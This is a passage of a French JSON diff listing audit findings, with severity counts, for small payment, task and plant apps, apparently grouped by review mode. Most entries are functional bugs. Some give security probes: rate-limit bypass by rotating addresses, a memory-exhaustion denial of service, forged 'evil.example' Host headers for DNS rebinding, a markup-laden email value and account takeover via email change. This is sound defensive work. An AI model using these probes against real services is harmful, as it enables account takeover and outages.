+      "preuve": "8 POST /connexion simultanés avec le bon mot de passe sur lina@ : 5 réponses 200, 3 réponses 429, sans aucun essai raté."
+     },
+     {
+      "titre": "POST /paiements accepte des montants démesurés",
+      "gravite": "mineur",
+      "preuve": "montant=9007199254740991 (environ 90 000 milliards d'euros) : 201. Une faute de saisie est journalisée sans contrôle."
+     },
+     {
+      "titre": "PUT /moi accepte un téléphone sans aucun chiffre",
+      "gravite": "mineur",
+      "preuve": "telephone = 6 espaces, \"......\" ou \"------\" : 200, et le numéro précédent est remplacé."
+     },
+     {
+      "titre": "PUT /moi répond 200 sans rien changer si le corps n'est pas en JSON",
+      "gravite": "mineur",
+      "preuve": "Content-Type application/x-www-form-urlencoded, corps telephone=0199123456 : 200 avec l'ancienne fiche. Le README promet 400 pour des données invalides."
+     },
+     {
+      "titre": "PUT /moi accepte un caractère nul dans l'email",
+      "gravite": "mineur",
+      "preuve": "email=\"a\\u0000@b.c\" : 200, enregistré tel quel."
+     },
+     {
+      "titre": "/sante répond ok alors qu'aucun paiement ne peut être enregistré",
+      "gravite": "mineur",
+      "preuve": "JOURNAL dans un dossier absent : le serveur démarre et GET /sante répond {ok:true} ; les paiements répondent 500 (test fourni). Le défaut de configuration ne se voit qu'au premier paiement."
+     }
+    ]
+   }
+  ],
+  "rapide": [
+   {
+    "grave": 3,
+    "moyen": 5,
+    "mineur": 2,
+    "defauts": [
+     {
+      "titre": "Un changement d'email ou de téléphone confirmé par 200 disparaît au redémarrage (limite annoncée dans le README)",
+      "gravite": "grave",
+      "preuve": "PUT /moi {email:'nouveau@exemple.test'} -> 200, connexion avec le nouvel email -> 200. Après redémarrage : nouvel email -> 401, ancien email -> 200."
+     },
+     {
+      "titre": "Après une écriture interrompue du journal, le paiement suivant répond 201 mais devient illisible",
+      "gravite": "grave",
+      "preuve": "Disque plein simulé (ulimit -f 1) : 8 paiements 201, le 9e 500 et laisse une ligne tronquée sans retour à la ligne. Après redémarrage sans limite, un paiement de 5555 -> 201, mais il est collé à la ligne tronquée : la ligne 9 n'est pas un JSON valide. Cause : appendFileSync sans réparation ni contrôle de la fin du fichier (serveur.js, POST /paiements)."
+     },
+     {
+      "titre": "Un paiement renvoyé est enregistré deux fois (limite annoncée dans le README)",
+      "gravite": "grave",
+      "preuve": "Deux POST /paiements identiques {abonnement:1, montant:2990} -> deux 201 avec deux id différents, deux lignes de 2990 dans le journal."
+     },
+     {
+      "titre": "En suivant la procédure « Lancer » du README, le serveur démarre et se dit en bonne santé alors que les paiements peuvent tous échouer",
+      "gravite": "moyen",
+      "preuve": "La procédure ne règle pas JOURNAL. Avec le chemin par défaut et /var/club absent : démarrage normal, GET /sante -> 200 {ok:true}, POST /paiements -> 500 (ENOENT). Le tableau signale que le dossier doit exister, mais rien ne le vérifie au démarrage."
+     },
+     {
+      "titre": "La limite d'essais de connexion se contourne en changeant d'adresse IPv6 ; aucune limite par compte",
+      "gravite": "moyen",
+      "preuve": "RELAIS=1, 100 mots de passe faux sur lina@exemple.test, chacun avec une adresse différente du même 2001:db8:1:2::/64 (X-Forwarded-For posé comme le ferait le relais) : 100 réponses 401, aucun 429."
+     },
+     {
+      "titre": "PUT /moi répond 200 sans rien changer quand le corps n'est pas en JSON",
+      "gravite": "moyen",
+      "preuve": "Content-Type application/x-www-form-urlencoded, corps email=neuf%40exemple.test -> 200 avec l'ancien email. Le README promet 400 pour un corps illisible. Un corps {} donne aussi 200."
+     },
+     {
+      "titre": "Un téléphone sans aucun chiffre est accepté",
+      "gravite": "moyen",
+      "preuve": "PUT /moi avec telephone '......', '      ' (six espaces) ou '------' -> 200 et la valeur est enregistrée ; le README promet 422 pour une valeur invalide."
+     },
+     {
+      "titre": "Des emails inutilisables ou trompeurs sont acceptés",
+      "gravite": "moyen",
+      "preuve": "PUT /moi -> 200 pour 'a@b..c', 'x\\u0000@exemple.test' et 'marc\\u200b@exemple.test' (visuellement identique à l'email d'un autre abonné, sans 409)."
+     },
+     {
+      "titre": "L'outil d'empreinte accepte un mot de passe que la connexion refusera toujours",
+      "gravite": "mineur",
+      "preuve": "node outils/empreinte.js avec 201 caractères produit une empreinte ; la connexion avec ce mot de passe -> 401, car serveur.js le limite à 200."
+     },
+     {
+      "titre": "Un gérant peut utiliser PUT /moi, réservé par la documentation aux abonnés",
+      "gravite": "mineur",
+      "preuve": "PUT /moi {telephone:'01 99 00 00 33'} avec le jeton du gérant -> 200 et modification appliquée."
+     }
+    ]
+   },
+   {
+    "grave": 2,
+    "moyen": 5,
+    "mineur": 3,
+    "defauts": [
+     {
+      "titre": "Après une écriture interrompue, le paiement suivant répond 201 mais sa ligne est illisible",
+      "gravite": "grave",
+      "preuve": "Journal amené près d'une limite de taille (ulimit -f 1) : POST /paiements répond 500 et laisse une ligne tronquée sans saut de ligne. Après redémarrage sans la limite, le paiement suivant (abonnement 2, 29900) répond 201, mais il est collé au fragment : {\"id\":…,\"abonnement\":1,\"montant{\"id\":…,\"abonnement\":2,\"montant\":29900,…}. La ligne n'est plus du JSON : un paiement confirmé est perdu pour toute lecture ligne à ligne. Panne simulée par ulimit ; disque plein non essayé. Cause : ajout dans serveur.js (POST /paiements) sans retrait du fragment ni contrôle de fin de ligne."
+     },
+     {
+      "titre": "La limite de 5 échecs par compte se contourne en changeant d'adresse",
+      "gravite": "grave",
+      "preuve": "Le README promet 429 « après 5 échecs sur un compte ». 200 mots de passe faux sur gerance@exemple.test, 5 par adresse depuis 40 adresses (127.0.0.2 à .41) : 200 réponses 401, aucun 429. La clé du compteur est « IP|email » (serveur.js, /connexion) : le compte gérant, qui enregistre les paiements, n'a aucun plafond global."
+     },
+     {
+      "titre": "Une seule adresse, même déjà bloquée, fait grossir la mémoire jusqu'à pouvoir arrêter l'API",
+      "gravite": "moyen",
+      "preuve": "Emails tous différents envoyés depuis une adresse : après 50 réponses 401, tout est 429, mais chaque requête crée quand même une entrée gardée 15 min (400 000 requêtes : 400 001 entrées, tas de 158 Mo). Avec --max-old-space-size=96, le processus meurt (« JavaScript heap out of memory ») après environ 230 000 requêtes, en moins d'une minute. Avec le tas par défaut, l'arrêt n'a pas été reproduit. Cause : compteur(`ip|email`) est appelé avant le test de la limite par adresse."
+     },
+     {
+      "titre": "Des connexions justes et simultanées sont refusées en 429",
+      "gravite": "moyen",
+      "preuve": "10 POST /connexion simultanés avec le bon mot de passe, même compte et même adresse, sans aucun échec préalable : 5 réponses 200 et 5 réponses 429. Le README réserve le 429 aux échecs. Chaque essai est compté comme un échec tant que le hachage n'est pas terminé."
+     },
+     {
+      "titre": "Le serveur démarre et se dit en bonne santé alors qu'aucun paiement ne peut être enregistré",
+      "gravite": "moyen",
+      "preuve": "JOURNAL=/tmp/audit/absent/x (dossier inexistant) : le serveur démarre et GET /sante répond 200 {ok:true}. Le test fourni confirme que POST /paiements répond alors 500. Rien n'est vérifié au démarrage : une erreur de réglage ou de droits n'apparaît qu'au premier paiement."
+     },
+     {
+      "titre": "PUT /moi accepte des emails invalides, dont une copie visuelle de celui du gérant",
+      "gravite": "moyen",
+      "preuve": "Réponses 200 pour « gerance@exemple.test » suivi d'un caractère invisible U+200B (le contrôle 409 ne le voit pas comme un doublon), « a\\u0000@b.c », « <img/src=x>@a.b » et « a@b..c ». Le contrat promet 422 pour une valeur invalide. Un outil qui afficherait ces valeurs sans échappement serait exposé (aucun outil de ce type n'est livré)."
+     },
+     {
+      "titre": "PUT /moi accepte des numéros de téléphone sans aucun chiffre",
+      "gravite": "moyen",
+      "preuve": "{\"telephone\":\"......\"}, {\"telephone\":\"      \"} (6 espaces) et {\"telephone\":\"(((((( \"} répondent 200 et remplacent le numéro, au lieu du 422 promis."
+     },
+     {
+      "titre": "PUT /moi répond 200 sans rien changer si le corps n'est pas déclaré en JSON",
+      "gravite": "mineur",
+      "preuve": "Corps email=nouveau%40exemple.test en application/x-www-form-urlencoded, ou JSON envoyé en text/plain : réponse 200 avec l'ancienne fiche. Le client croit sa modification enregistrée."
+     },
+     {
+      "titre": "TRUST_PROXY=true est accepté sans avertissement et reste sans effet",
+      "gravite": "mineur",
+      "preuve": "Avec TRUST_PROXY=true : 5 échecs avec X-Forwarded-For 10.0.0.1, puis le bon mot de passe avec X-Forwarded-For 10.0.0.2 répond 429. Number('true') vaut NaN : tous les visiteurs partagent la même limite. Le README demande un nombre, mais rien ne signale l'erreur."
+     },
+     {
+      "titre": "Un mot de passe de plus de 200 caractères est accepté au démarrage mais ne permet jamais de se connecter",
+      "gravite": "mineur",
+      "preuve": "MOTDEPASSE_1 de 201 caractères : le serveur démarre, et la connexion avec ce mot de passe exact répond 401. Le README n'annonce qu'un minimum."
+     }
+    ]
+   }
+  ],
+  "equipe": [
+   {
+    "grave": 0,
+    "moyen": 1,
+    "mineur": 4,
+    "defauts": [
+     {
+      "titre": "Un jeton suffit pour changer l'email de connexion : le titulaire ne peut plus se connecter",
+      "gravite": "moyen",
+      "preuve": "Sur une copie : PUT /moi {\"email\":\"intrus@exemple.test\"} avec seulement le jeton d'un abonné (mot de passe non redemandé) → 200. Ensuite POST /connexion avec l'ancien email et le bon mot de passe → 401. L'API n'offre aucun moyen de récupérer le compte : il faut modifier comptes.json à la main. Suppose un jeton volé ou un téléphone laissé ouvert. Le contrat du README ne demande pas le mot de passe : c'est une faiblesse de conception, pas un écart à la documentation."
+     },
+     {
+      "titre": "La commande du README pour créer un mot de passe retire les espaces de début et de fin",
+      "gravite": "mineur",
+      "preuve": "Avec « read -rs MDP; printf %s \"$MDP\" | node hacher.js » et la saisie « '  phrase de passe fictive  ' » (espaces compris) : POST /connexion avec cette saisie exacte → 401, avec « phrase de passe fictive » sans les espaces → 200. L'empreinte n'est pas celle du mot de passe tapé, sans aucun avertissement."
+     },
+     {
+      "titre": "Un mot de passe accentué est refusé si le clavier encode les accents autrement",
+      "gravite": "mineur",
+      "preuve": "Empreinte créée par hacher.js pour « mot-de-passe-été-fictif » (é précomposé, NFC) : la connexion en NFC réussit, la même chaîne visuelle en NFD (e + U+0301) → 401. Ni hacher.js ni /connexion ne normalisent. Non vérifié sur un vrai téléphone : seul l'envoi des deux encodages a été joué."
+     },
+     {
+      "titre": "Depuis un navigateur, une application ne peut pas lire Retry-After sur un 429",
+      "gravite": "mineur",
+      "preuve": "Avec ORIGINES=http://club.test, la réponse 429 porte Access-Control-Allow-Origin et Retry-After: 900, mais aucun Access-Control-Expose-Headers : selon la règle CORS, le script de la page ne peut pas lire Retry-After, que le README annonce. En-têtes vérifiés avec curl, pas dans un navigateur. Les applications mobiles natives ne sont pas concernées."
+     },
+     {
+      "titre": "Le fichier des comptes créé en suivant le README reste lisible par les autres utilisateurs de la machine",
+      "gravite": "mineur",
+      "preuve": "Après « cp comptes.exemple.json comptes.json » (umask 022) et ajout des empreintes, ls -l affiche -rw-r--r-- : emails, téléphones et empreintes sont lisibles localement, et le serveur démarre sans rien signaler. Les droits ne passent à 0600 qu'au premier PUT /moi réussi."
+     }
+    ]
+   }
+  ]
+ },
+ "app-api": {
+  "seul": [
+   {
+    "grave": 1,
+    "moyen": 1,
+    "mineur": 6,
+    "defauts": [
+     {
+      "titre": "L'en-tête Host n'est pas vérifié : l'API sans authentification est exposée au DNS rebinding",
+      "gravite": "grave",
+      "preuve": "Serveur lancé sur une copie. GET /api/tasks avec 'Host: evil.example:3999' renvoie 200 et toute la liste ; POST avec ce Host et 'Origin: http://evil.example:3999' en JSON renvoie 201. Un site dont le nom de domaine est redirigé vers 127.0.0.1 pourrait donc lire, ajouter et supprimer des tâches, malgré l'écoute locale. Reproduit par en-têtes forgés ; l'attaque DNS complète dans un navigateur n'a pas été jouée."
+     },
+     {
+      "titre": "Après redémarrage, l'identifiant d'une tâche supprimée est réattribué : une ancienne référence supprime ou modifie une autre tâche",
+      "gravite": "moyen",
+      "preuve": "Créer 'A' (id 1) et 'ancienne' (id 2), DELETE /api/tasks/2, redémarrer, créer 'nouvelle' : elle reçoit l'id 2. Un DELETE /api/tasks/2 venant d'un client ou d'un onglet resté sur 'ancienne' renvoie 204 et supprime 'nouvelle'."
+     },
+     {
+      "titre": "Le texte saisi pendant l'enregistrement de la tâche précédente est effacé",
+      "gravite": "mineur",
+      "preuve": "Chrome sans interface, réponses retardées de 500 ms : envoyer 'Lait', puis remplir le champ avec la tâche suivante avant la réponse. Au retour, form.reset() vide le champ (valeur \"\"). Sans latence ajoutée, la fenêtre est très courte."
+     },
+     {
+      "titre": "Appuyer deux fois sur Entrée crée la tâche en double",
+      "gravite": "mineur",
+      "preuve": "Chrome sans interface, réponses retardées de 500 ms : saisir 'Pain', Entrée, Entrée. La liste affiche 'Pain' deux fois ; rien ne bloque le formulaire pendant l'envoi."
+     },
+     {
+      "titre": "Le focus clavier est perdu après avoir coché une tâche",
+      "gravite": "mineur",
+      "preuve": "Chrome sans interface : placer le focus sur la case de la première tâche, appuyer sur Espace. Après le réaffichage, document.activeElement est BODY : un utilisateur au clavier ou au lecteur d'écran doit reparcourir la page."
+     },
+     {
+      "titre": "« Supprimer » efface définitivement la tâche sans confirmation ni annulation",
+      "gravite": "mineur",
+      "preuve": "Chrome sans interface : un seul clic sur 'Supprimer' retire la tâche (3 lignes puis 2), sans dialogue ni moyen de la restaurer."
+     },
+     {
+      "titre": "Un titre invisible est accepté et crée une tâche apparemment vide",
+      "gravite": "mineur",
+      "preuve": "POST {\"title\":\"\\u200b\"} renvoie 201 avec un titre composé du seul caractère de largeur nulle."
+     },
+     {
+      "titre": "La limite annoncée de 200 caractères refuse 101 émojis",
+      "gravite": "mineur",
+      "preuve": "POST d'un titre de 101 '😀' : 400 « title : texte de 1 à 200 caractères requis ». La longueur est comptée en unités UTF-16, pas en caractères."
+     }
+    ]
+   },
+   {
+    "grave": 1,
+    "moyen": 5,
+    "mineur": 5,
+    "defauts": [
+     {
+      "titre": "L'en-tête Host n'est pas vérifié : l'API sans authentification est exposée au « DNS rebinding »",
+      "gravite": "grave",
+      "preuve": "GET /api/tasks avec « Host: evil.example:8765 » répond 200 avec la liste ; POST avec Host et Origin « evil.example » répond 201 et crée la tâche. Un site malveillant qui fait pointer son domaine vers 127.0.0.1 pourrait donc lire, modifier et effacer les tâches. Seule l'acceptation côté serveur a été reproduite, pas une attaque complète depuis un navigateur."
+     },
+     {
+      "titre": "« Supprimer » efface définitivement la tâche au premier clic, sans confirmation ni annulation",
+      "gravite": "moyen",
+      "preuve": "Chrome : un clic sur « Supprimer » fait passer la liste de 3 à 2 tâches, sans aucune boîte de dialogue ni bouton d'annulation."
+     },
+     {
+      "titre": "Valider deux fois pendant l'envoi crée la tâche en double",
+      "gravite": "moyen",
+      "preuve": "Chrome avec 800 ms de latence simulée : saisir « double » puis appuyer deux fois sur Entrée donne la liste ['double', 'double']. Le formulaire reste actif pendant la requête."
+     },
+     {
+      "titre": "Le texte tapé pendant un ajout est effacé à l'arrivée de la réponse",
+      "gravite": "moyen",
+      "preuve": "Chrome avec 800 ms de latence : ajouter « première », puis remplacer aussitôt le champ par « seconde en cours de frappe ». Après la réponse, le champ est vide (form.reset())."
+     },
+     {
+      "titre": "Impossible de renommer une tâche depuis la page, alors que l'API le permet",
+      "gravite": "moyen",
+      "preuve": "La page ne contient aucun champ ni bouton de modification du titre (0 élément éditable dans la liste). PATCH accepte pourtant « title ». Pour corriger une faute, il faut supprimer puis recréer la tâche."
+     },
+     {
+      "titre": "Au clavier, le focus est perdu après avoir coché une tâche",
+      "gravite": "moyen",
+      "preuve": "Chrome : focus sur la première case puis barre d'espace ; document.activeElement devient BODY, car toute la liste est reconstruite. Il faut reparcourir la page avec Tab."
+     },
+     {
+      "titre": "Serveur injoignable : message technique en anglais « Failed to fetch »",
+      "gravite": "mineur",
+      "preuve": "Page ouverte, serveur arrêté, puis ajout d'une tâche : le message affiché est « Failed to fetch » dans une interface en français. L'ancienne liste reste affichée."
+     },
+     {
+      "titre": "Un titre trop long collé dans le champ est tronqué sans avertissement",
+      "gravite": "mineur",
+      "preuve": "Chrome : insertion de 250 caractères, le champ en garde 200 et la zone d'erreur reste vide."
+     },
+     {
+      "titre": "PUT, HEAD et OPTIONS renvoient une page HTML 501 en anglais au lieu d'une erreur JSON",
+      "gravite": "mineur",
+      "preuve": "PUT /api/tasks et OPTIONS /api/tasks répondent 501 avec « <!DOCTYPE HTML> ... Error response », et HEAD répond 501. Le README annonce des erreurs de la forme {\"error\": ...}."
+     },
+     {
+      "titre": "Un titre invisible est accepté et crée une tâche vide à l'écran",
+      "gravite": "mineur",
+      "preuve": "POST {\"title\": \"\\u200b\"} (espace de largeur nulle) répond 201 : strip() ne le retire pas."
+     },
+     {
+      "titre": "Aucun message quand la liste est vide",
+      "gravite": "mineur",
+      "preuve": "Chrome, base vide : le texte de la page se limite à « Mes tâches » et « Ajouter »."
+     }
+    ]
+   }
+  ],
+  "equipe": [
+   {
+    "grave": 0,
+    "moyen": 3,
+    "mineur": 4,
+    "defauts": [
+     {
+      "titre": "La page restée ouverte ne se met pas à jour au changement de jour : les échéances affichées sont fausses",
+      "gravite": "moyen",
+      "preuve": "Chrome sans interface, date du serveur simulée : « Menthe », tous les 1 jour, affiche « À arroser demain ». Après passage au lendemain et envoi des événements focus et visibilitychange, la page dit toujours « À arroser demain », alors que GET /api/plantes renvoie jours_restants = 0. Une plante à arroser peut ainsi être oubliée jusqu'au rechargement. public/app.js n'appelle afficher() qu'au chargement et après une action."
+     },
+     {
+      "titre": "Un clic sur « Arrosée » par erreur écrase la date du dernier arrosage, sans confirmation ni annulation",
+      "gravite": "moyen",
+      "preuve": "« Orchidée », « En retard de 21 jours. Dernier arrosage : 01/12/2026 ». Un seul clic sur « Arrosée » : « À arroser dans 10 jours. Dernier arrosage : 01/01/2027 » (date simulée du jour). La page n'offre aucun moyen de rétablir l'ancienne date, et la plante assoiffée quitte le haut de la liste."
+     },
+     {
+      "titre": "Impossible de modifier une plante depuis la page (nom, fréquence, date)",
+      "gravite": "moyen",
+      "preuve": "Dans Chrome, chaque carte n'a que les boutons « Arrosée » et « Supprimer ». L'API accepte pourtant PATCH /api/plantes/{id}, que public/app.js n'appelle jamais. Pour corriger une fréquence ou une faute de frappe, il faut supprimer la plante et la ressaisir."
+     },
+     {
+      "titre": "Des noms ordinaires (espace insécable, emoji composé) sont refusés avec un message qui parle à tort de longueur",
+      "gravite": "mineur",
+      "preuve": "POST /api/plantes avec « Ficus : salon » (U+00A0), « Rosier ? » (U+202F) ou « 👩‍🌾 potager » : 422 « Le nom doit compter de 1 à 60 caractères. », alors que ces noms font moins de 20 caractères. Même message dans la page pour « Ficus : salon ». La cause est nom.isprintable() dans serveur.py."
+     },
+     {
+      "titre": "Une plante déjà supprimée ailleurs reste affichée après l'erreur",
+      "gravite": "mineur",
+      "preuve": "Page ouverte avec 8 plantes, la première supprimée par un autre appel DELETE (comme depuis un second onglet). Clic sur son bouton « Arrosée » : « Cette plante n'existe pas ou plus. », mais la liste garde 8 cartes, dont « Plante 1 », jusqu'au rechargement."
+     },
+     {
+      "titre": "Avec --port 80, la page et l'API refusent toutes les demandes normales (403)",
+      "gravite": "mineur",
+      "preuve": "python3 serveur.py --port 80 démarre et annonce http://127.0.0.1:80. curl http://127.0.0.1/ répond 403 HOTE_REFUSE « Adresse non autorisée. » : sur le port 80, l'en-tête Host ne contient pas le port, que serveur.py exige."
+     },
+     {
+      "titre": "Une erreur d'ouverture de la base est présentée comme un problème de port, ou affiche une trace Python",
+      "gravite": "mineur",
+      "preuve": "--port 0 --base <fichier>/a.db : « Impossible d'ouvrir le port 0 ([Errno 17] File exists…). Essayez --port 0. ». Avec un fichier de base corrompu : trace brute « sqlite3.DatabaseError: file is not a database »."
+     }
+    ]
+   },
+   {
+    "grave": 0,
+    "moyen": 2,
+    "mineur": 4,
+    "defauts": [
+     {
+      "titre": "Changer de filtre pendant un renommage efface la saisie sans prévenir",
+      "gravite": "moyen",
+      "preuve": "Navigateur (Chrome) : « Modifier » sur « Alpha », saisir « Alpha saisie longue » sans enregistrer, cliquer « Faites » puis « Toutes ». Le champ d'édition a disparu, la ligne affiche « Alpha » et le texte saisi est perdu."
+     },
+     {
+      "titre": "Sous le filtre « Faites », la tâche ajoutée n'apparaît pas et la page affiche « Aucune tâche ici. »",
+      "gravite": "moyen",
+      "preuve": "Navigateur : cliquer « Faites » (liste vide), saisir « Invisible ici », « Ajouter ». Le champ se vide, aucune erreur, 0 ligne et « Aucune tâche ici. » : rien n'indique que la tâche a été créée, ce qui pousse à la ressaisir et à créer des doublons."
+     },
+     {
+      "titre": "Renommer une tâche supprimée ailleurs laisse une ligne fantôme et un compteur faux",
+      "gravite": "mineur",
+      "preuve": "Navigateur : ouvrir « Modifier » sur « Alpha », supprimer cette tâche par l'API (comme depuis un autre onglet), puis « Enregistrer ». Le message « Cette tâche ou cette adresse n'existe pas. » s'affiche, mais la ligne reste en édition et le compteur indique toujours « 2 tâches » : la liste n'est pas rechargée."
+     },
+     {
+      "titre": "Des titres totalement invisibles sont acceptés",
+      "gravite": "mineur",
+      "preuve": "POST /api/taches avec pour titre U+FE0F, U+3164, U+2800 ou U+034F seul : 201 à chaque fois, ce qui crée des tâches sans texte visible. API.md exige « au moins un caractère visible »."
+     },
+     {
+      "titre": "Un titre collé contenant une tabulation est refusé avec un message qui n'explique pas la cause",
+      "gravite": "mineur",
+      "preuve": "Saisir « a<tabulation>b » dans la page (cas d'un collage depuis un tableur) et « Ajouter » : « Le titre doit contenir de 1 à 200 caractères, sur une seule ligne. » alors que le titre fait 3 caractères sur une seule ligne. L'API répond 422 TITRE_INVALIDE."
+     },
+     {
+      "titre": "Avec --port 80, l'application refuse toutes les requêtes du navigateur",
+      "gravite": "mineur",
+      "preuve": "python3 app.py --port 80 (lancé en root) démarre et annonce http://127.0.0.1:80, mais « curl http://127.0.0.1/ » et « curl http://localhost:80/api/taches » reçoivent 403 HOTE_REFUSE : l'en-tête Host omet le port 80, et le serveur l'exige."
+     }
+    ]
+   }
+  ],
+  "rapide": [
+   {
+    "grave": 0,
+    "moyen": 3,
+    "mineur": 1,
+    "defauts": [
+     {
+      "titre": "Des titres ordinaires sont refusés (espace insécable du français, emoji composés, tabulation collée), avec un message qui n'explique rien",
+      "gravite": "moyen",
+      "preuve": "POST /api/taches répond 422 pour « Appeler Paul\\u00a0: demain », « Payer 1\\u202f200\\u00a0€ », « Dîner 👨‍👩‍👧 », « a\\tb », « anti\\u00adgel » et « 買う\\u3000牛乳 ». Dans la page (Chrome), « Appeler le médecin\\u00a0: rappel » n'est pas ajouté et affiche « Le titre doit tenir sur une ligne, de 1 à 200 caractères. », alors que le texte respecte les deux conditions. Cause : titre.isprintable() dans titre_valide (serveur.py)."
+     },
+     {
+      "titre": "Un texte trop long collé dans la page est coupé sans avertissement",
+      "gravite": "moyen",
+      "preuve": "Chrome : insertion de 250 caractères dans « Nouvelle tâche » : le champ en garde 200, aucune alerte, et Entrée enregistre la tâche tronquée. Avec 150 emoji, seuls 100 sont enregistrés, alors que l'API en accepte 200. Cause : maxlength=\"200\" (public/index.html), qui coupe en silence et compte en unités UTF-16."
+     },
+     {
+      "titre": "Avec une longue liste, les messages d'erreur s'affichent hors de l'écran : l'action semble ne rien faire",
+      "gravite": "moyen",
+      "preuve": "Chrome en 375×667, 32 tâches, serveur arrêté, défilement en bas puis « Supprimer » (confirmation acceptée) : la tâche reste, et « Le serveur ne répond pas » est écrit dans #alerte, dont le bord bas est à -1629 px, donc invisible. La zone d'alerte n'existe qu'en haut de la page."
+     },
+     {
+      "titre": "Lancée sur le port 80, l'application refuse toutes les requêtes",
+      "gravite": "mineur",
+      "preuve": "python3 serveur.py --port 80, puis curl http://127.0.0.1/ et http://127.0.0.1/api/taches : 403 INTERDIT. Le client omet « :80 » dans Host, alors que verifier_origine exige « 127.0.0.1:80 » ou « localhost:80 »."
+     }
+    ]
+   },
+   {
+    "grave": 0,
+    "moyen": 3,
+    "mineur": 7,
+    "defauts": [
+     {
+      "titre": "Après un chargement raté, un ajout réussi affiche une liste réduite à la nouvelle tâche : les anciennes semblent perdues",
+      "gravite": "moyen",
+      "preuve": "Chrome, 3 tâches en base, GET /api/taches bloqué au chargement (panne simulée) puis rétabli. Ajout de « Nouvelle » : la page affiche seulement « Nouvelle » et « 1 à faire sur 1 », sans erreur. Les filtres ne rechargent pas la liste. Les 3 anciennes sont toujours en base et reviennent au rechargement. Cause : static/app.js, l'ajout complète un tableau jamais chargé."
+     },
+     {
+      "titre": "La page ne permet pas de modifier le titre d'une tâche, alors que l'API le permet",
+      "gravite": "moyen",
+      "preuve": "static/app.js, element() : chaque ligne n'a qu'une case à cocher et « Supprimer ». Le seul PATCH envoyé par la page porte sur « faite ». Pour corriger une faute de frappe, il faut supprimer la tâche puis la ressaisir."
+     },
+     {
+      "titre": "Une tâche supprimée ailleurs reste affichée après l'erreur « Cette tâche n'existe plus. »",
+      "gravite": "moyen",
+      "preuve": "Page ouverte, tâche supprimée par l'API (comme depuis un second onglet), puis case cochée : le message apparaît, mais la tâche reste dans la liste et le compteur indique « 4 à faire sur 4 » avec 3 tâches en base. Chaque nouveau clic redonne l'erreur jusqu'au rechargement de la page."
+     },
+     {
+      "titre": "Un texte collé trop long est coupé sans avertissement",
+      "gravite": "mineur",
+      "preuve": "Chrome : insertion de 260 « x » dans le champ, 200 conservés et enregistrés sans message. Avec 150 émojis, il n'en reste que 100, car maxlength compte des unités UTF-16 alors que le serveur et le README annoncent 200 caractères."
+     },
+     {
+      "titre": "Des titres invisibles ou à sens d'écriture inversé sont acceptés",
+      "gravite": "mineur",
+      "preuve": "POST {\"titre\":\"\\u200b\"} : 201, et la page montre une ligne vide avec case et « Supprimer » (vérifié sur capture d'écran). POST {\"titre\":\"\\u202eabc\"} : 201. verifier_titre ne filtre que les catégories Cc et Cs."
+     },
+     {
+      "titre": "Coller un texte contenant une tabulation (copie depuis un tableur) est refusé avec un message qui ne dit pas quoi corriger",
+      "gravite": "mineur",
+      "preuve": "Chrome : « Lait<TAB>oeufs » saisi puis « Ajouter » : « Le titre contient un caractère interdit. ». La tâche n'est pas créée et le caractère en cause ne se distingue pas d'une espace."
+     },
+     {
+      "titre": "Cocher une tâche dans le filtre « À faire » (ou la supprimer) renvoie le focus dans le champ de saisie",
+      "gravite": "mineur",
+      "preuve": "Chrome : filtre « À faire », focus sur la première case, clic : document.activeElement devient #titre. La case disparaît du filtre et agir() se rabat sur le champ. Au clavier, il faut retraverser la page à chaque tâche cochée ; sur téléphone, le clavier virtuel risque de s'ouvrir (non testé)."
+     },
+     {
+      "titre": "Le texte tapé pendant l'envoi d'une tâche est effacé",
+      "gravite": "mineur",
+      "preuve": "Chrome avec latence simulée de 1,5 s : « Premiere » envoyée, puis saisie de « Deuxieme en cours de frappe » avant la réponse. À la réponse, le champ est vidé et la seconde saisie est perdue (champ.value = \"\" après l'attente). Peu probable sur un serveur local rapide."
+     },
+     {
+      "titre": "Au démarrage, une erreur sur l'emplacement de la base est présentée comme un problème de port",
+      "gravite": "mineur",
+      "preuve": "TACHES_DB=/proc/nope/t.db python3 app.py --port 0 : « Impossible d’ouvrir le port 0 (No such file or directory). Essayez : python3 app.py --port 0 ». Le conseil reprend la commande qui vient d'échouer. main() traite tout OSError de creer_serveur comme une erreur de port."
+     },
+     {
+      "titre": "HEAD et les méthodes non prévues reçoivent une page HTML en anglais au lieu d'une erreur JSON",
+      "gravite": "mineur",
+      "preuve": "curl -I / : « 501 Unsupported method ('HEAD') ». curl -X FOO /api/taches : 501 en text/html (lang=\"en\"), alors que le README décrit des erreurs en JSON et que PUT reçoit bien un 405 JSON."
+     }
+    ]
+   }
+  ]
+ }
+}
